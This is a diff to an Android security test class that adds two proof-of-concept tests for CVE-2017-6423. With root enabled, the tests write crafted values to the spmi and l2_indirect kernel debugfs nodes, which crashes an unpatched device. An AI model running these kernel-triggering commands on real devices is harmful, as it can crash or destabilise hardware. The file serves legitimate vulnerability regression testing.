@@ -128,4 +128,39 @@ public class Poc17_04 extends SecurityTestCase {
         assertNotMatches("[\\s\\n\\S]*HAS A CORRUPTED REAR GUARD" +
                          "[\\s\\n\\S]*", logcatOut);
      }
-}
+
+     /**
+       *  b/32831370
+       */
+      @RootPermissionTest
+      public void testPocCVE_2017_6423_1() throws Exception {
+          if(containsDriver(getDevice(), "/sys/kernel/debug/spmi/spmi-0")) {
+              enableAdbRoot(getDevice());
+              AdbUtils.runCommandLine("echo 0x112233 > /sys/kernel/debug/spmi/spmi-0/address",
+                  getDevice());
+              AdbUtils.runCommandLine("echo 4 > /sys/kernel/debug/spmi/spmi-0/count",
+                  getDevice());
+              AdbUtils.runCommandLine("echo 0x01 0x02 0x03 > /sys/kernel/debug/spmi/spmi-0/data",
+                  getDevice());
+              // CTS begins the next test before device finishes rebooting,
+              // sleep to allow time for device to reboot.
+              Thread.sleep(60000);
+          }
+     }
+
+     /**
+       *  b/32831370
+       */
+      public void testPocCVE_2017_6423_2() throws Exception {
+          if(containsDriver(getDevice(), "/sys/kernel/debug/l2_indirect")) {
+              enableAdbRoot(getDevice());
+              AdbUtils.runCommandLine("echo 0x0 > /sys/kernel/debug/l2_indirect/address",
+                  getDevice());
+              AdbUtils.runCommandLine("cat /sys/kernel/debug/l2_indirect/get",
+                  getDevice());
+              // CTS begins the next test before device finishes rebooting,
+              // sleep to allow time for device to reboot.
+              Thread.sleep(60000);
+          }
+      }
+ }
